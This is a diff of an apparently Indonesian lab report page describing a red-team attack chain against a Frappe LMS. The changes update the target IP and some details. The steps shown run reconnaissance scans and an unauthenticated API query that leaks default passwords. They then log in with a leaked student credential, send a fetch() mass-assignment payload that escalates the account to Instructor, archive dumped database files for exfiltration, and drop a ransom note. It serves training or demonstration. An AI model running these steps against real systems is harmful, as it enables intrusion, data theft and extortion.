@@ -67,7 +67,7 @@
               <div class="card-num">RED TEAM &middot; AKSI PENYERANG</div>
               <h3>Port Scanning (Nmap)</h3>
               <p><strong>Tujuan:</strong> Memindai port terbuka dan versi layanan pada server target LMS</p>
-              <p><strong>Aktivitas/Command:</strong> <code>nmap -sV -sC 192.168.43.159</code></p>
+              <p><strong>Aktivitas/Command:</strong> <code>nmap -sV -sC 10.10.206.21</code></p>
               <figure class="shot"><img src="assets/results/s01-attack-1.png" loading="lazy" alt="Red Team Step 01"><figcaption><strong>Layar Penyerang:</strong> eksekusi Langkah 01.</figcaption></figure>
             </div>
             <div class="card">
@@ -93,7 +93,7 @@
               <div class="card-num">RED TEAM &middot; AKSI PENYERANG</div>
               <h3>Technology Fingerprinting (WhatWeb)</h3>
               <p><strong>Tujuan:</strong> Mengidentifikasi teknologi web server, framework, dan header aplikasi</p>
-              <p><strong>Aktivitas/Command:</strong> <code>whatweb -v http://192.168.43.159</code></p>
+              <p><strong>Aktivitas/Command:</strong> <code>whatweb -v http://10.10.206.21</code></p>
               <figure class="shot"><img src="assets/results/s02-attack-1.png" loading="lazy" alt="Red Team Step 02"><figcaption><strong>Layar Penyerang:</strong> eksekusi Langkah 02.</figcaption></figure>
             </div>
             <div class="card">
@@ -119,7 +119,7 @@
               <div class="card-num">RED TEAM &middot; AKSI PENYERANG</div>
               <h3>Web Vulnerability Scanning (Nikto)</h3>
               <p><strong>Tujuan:</strong> Memindai kerentanan web, misconfig, dan file sensitif pada server</p>
-              <p><strong>Aktivitas/Command:</strong> <code>nikto -h http://192.168.43.159</code></p>
+              <p><strong>Aktivitas/Command:</strong> <code>nikto -h http://10.10.206.21</code></p>
               <figure class="shot"><img src="assets/results/s03-attack-1.png" loading="lazy" alt="Red Team Step 03"><figcaption><strong>Layar Penyerang:</strong> eksekusi Langkah 03.</figcaption></figure>
             </div>
             <div class="card">
@@ -145,7 +145,7 @@
               <div class="card-num">RED TEAM &middot; AKSI PENYERANG</div>
               <h3>Directory Brute-Force (Gobuster)</h3>
               <p><strong>Tujuan:</strong> Menemukan direktori dan path tersembunyi pada web LMS</p>
-              <p><strong>Aktivitas/Command:</strong> <code>gobuster dir -u http://192.168.43.159 -w /usr/share/wordlists/dirb/common.txt</code></p>
+              <p><strong>Aktivitas/Command:</strong> <code>gobuster dir -u http://10.10.206.21 -w /usr/share/wordlists/dirb/common.txt</code></p>
               <figure class="shot"><img src="assets/results/s04-attack-1.png" loading="lazy" alt="Red Team Step 04"><figcaption><strong>Layar Penyerang:</strong> eksekusi Langkah 04.</figcaption></figure>
             </div>
             <div class="card">
@@ -171,7 +171,7 @@
               <div class="card-num">RED TEAM &middot; AKSI PENYERANG</div>
               <h3>API Endpoint Enumeration (ffuf)</h3>
               <p><strong>Tujuan:</strong> Mengenumerasi endpoint API internal Frappe LMS yang dapat diakses</p>
-              <p><strong>Aktivitas/Command:</strong> <code>ffuf -u http://192.168.43.159/api/method/lms.lms.api.FUZZ -w lms_methods.txt</code></p>
+              <p><strong>Aktivitas/Command:</strong> <code>ffuf -u http://10.10.206.21/api/method/lms.lms.api.FUZZ -w lms_methods.txt</code></p>
               <figure class="shot"><img src="assets/results/s05-attack-1.png" loading="lazy" alt="Red Team Step 05"><figcaption><strong>Layar Penyerang:</strong> eksekusi Langkah 05.</figcaption></figure>
             </div>
             <div class="card">
@@ -197,7 +197,7 @@
               <div class="card-num">RED TEAM &middot; AKSI PENYERANG</div>
               <h3>Information Disclosure (Kebocoran Endpoint API LMS)</h3>
               <p><strong>Tujuan:</strong> Mengambil default password dan format akun mahasiswa tanpa autentikasi (CWE-200)</p>
-              <p><strong>Aktivitas/Command:</strong> <code>curl -s http://192.168.43.159/api/method/lms.lms.api.get_lms_settings</code></p>
+              <p><strong>Aktivitas/Command:</strong> <code>curl -s http://10.10.206.21/api/method/lms.lms.api.get_lms_settings</code></p>
               <figure class="shot"><img src="assets/results/s06-attack-1.png" loading="lazy" alt="Red Team Step 06"><figcaption><strong>Layar Penyerang:</strong> eksekusi Langkah 06.</figcaption></figure>
             </div>
             <div class="card">
@@ -227,7 +227,7 @@
               <div class="card-num">RED TEAM &middot; AKSI PENYERANG</div>
               <h3>Initial Access - Login Akun Mahasiswa (Kredensial Bocor)</h3>
               <p><strong>Tujuan:</strong> Masuk ke portal LMS memakai kredensial default yang bocor dari Fase 1</p>
-              <p><strong>Aktivitas/Command:</strong> <code>POST http://192.168.43.159/api/method/login (adi.munawir231027@student... / Mahasiswa123!)</code></p>
+              <p><strong>Aktivitas/Command:</strong> <code>POST http://10.10.206.21/api/method/login (adi.fajarwati220696@student.univ-xyz.ac.id / Mahasiswa123!)</code></p>
               <figure class="shot"><img src="assets/results/s07-attack-1.png" loading="lazy" alt="Red Team Step 07"><figcaption><strong>Layar Penyerang:</strong> eksekusi Langkah 07.</figcaption></figure>
             </div>
             <div class="card">
@@ -257,7 +257,7 @@
               <div class="card-num">RED TEAM &middot; AKSI PENYERANG</div>
               <h3>Broken Access Control / BAC (Mass Assignment &amp; Role Escalation)</h3>
               <p><strong>Tujuan:</strong> Menaikkan hak akses akun Mahasiswa menjadi Instructor via injeksi field roles (CWE-285)</p>
-              <p><strong>Aktivitas/Command:</strong> <code>fetch(&quot;http://192.168.43.159/api/method/lms.lms.api.update_profile_settings&quot;, {method:&quot;POST&quot;, body:&#x27;{&quot;settings&quot;:&quot;{\&quot;roles\&quot;:[\&quot;Instructor\&quot;]}&quot;}&#x27;})</code></p>
+              <p><strong>Aktivitas/Command:</strong> <code>fetch(&quot;http://10.10.206.21/api/method/lms.lms.api.update_profile_settings&quot;, {method:&quot;POST&quot;, body:&#x27;{&quot;settings&quot;:&quot;{\&quot;roles\&quot;:[\&quot;Instructor\&quot;]}&quot;}&#x27;})</code></p>
               <figure class="shot"><img src="assets/results/s08-attack-1.png" loading="lazy" alt="Red Team Step 08"><figcaption><strong>Layar Penyerang:</strong> eksekusi Langkah 08.</figcaption></figure>
             </div>
             <div class="card">
@@ -481,7 +481,7 @@
               <div class="card-num">RED TEAM &middot; AKSI PENYERANG</div>
               <h3>Data Staging &amp; Archiving di /tmp</h3>
               <p><strong>Tujuan:</strong> Mengumpulkan dan mengarsipkan seluruh hasil dump database sebelum dienkripsi &amp; dieksfiltrasi</p>
-              <p><strong>Aktivitas/Command:</strong> <code>tar czf /tmp/loot_all.tar.gz -C /tmp loot_mariadb.txt loot_skylearn_full.sql loot_mahasiswa.csv loot_nilai.csv</code></p>
+              <p><strong>Aktivitas/Command:</strong> <code>tar czf /tmp/loot_all.tar.gz -C /tmp loot_mariadb.txt loot_skylearn_full.sql loot_mahasiswa.csv loot_nilai.csv loot_dosen.csv</code></p>
               <figure class="shot"><img src="assets/results/s16-attack-1.png" loading="lazy" alt="Red Team Step 16"><figcaption><strong>Layar Penyerang:</strong> eksekusi Langkah 16.</figcaption></figure>
             </div>
             <div class="card">
@@ -584,7 +584,7 @@
             <div class="card">
               <div class="card-num">RED TEAM &middot; AKSI PENYERANG</div>
               <h3>Pembuatan Ransom Note (RANSOM_NOTE.txt)</h3>
-              <p><strong>Tujuan:</strong> Meninggalkan pesan tebusan ransomware di server target</p>
+              <p><strong>Tujuan:</strong> Meninggalkan pesan tebusan RANSOM_NOTE.txt pada direktori situs lms.localhost / /tmp</p>
               <p><strong>Aktivitas/Command:</strong> <code>cat &gt; /tmp/RANSOM_NOTE.txt &lt;&lt;&#x27;EOF&#x27; ... YOUR DATA HAS BEEN ENCRYPTED ... EOF</code></p>
               <figure class="shot"><img src="assets/results/s20-attack-1.png" loading="lazy" alt="Red Team Step 20"><figcaption><strong>Layar Penyerang:</strong> eksekusi Langkah 20.</figcaption></figure>
             </div>
